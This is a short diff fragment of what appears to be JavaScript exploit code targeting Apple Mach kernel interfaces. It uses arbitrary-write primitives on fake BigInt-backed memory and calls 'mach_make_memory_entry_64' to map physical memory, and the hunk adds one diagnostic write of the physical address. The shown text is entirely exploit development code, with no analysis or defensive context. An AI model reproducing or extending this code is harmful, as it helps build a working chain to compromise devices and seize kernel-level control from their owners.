@@ -971,6 +971,7 @@
     // Skip LOG — XHR can hang
     memory_object = new_bigint();
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3033000000n); // "CPM03\0\0\0" — after new_bigint
+    uwrite64(_marker_surface + 0x3F20n, physical_mapping_address); // diag: physical addr
     kr = mach_make_memory_entry_64(mach_task_self(), get_bigint_addr(size), physical_mapping_address, VM_PROT_DEFAULT, get_bigint_addr(memory_object), 0n);
     if (kr != KERN_SUCCESS) {
       LOG("[-] mach_make_memory_entry_64 failed!!!");
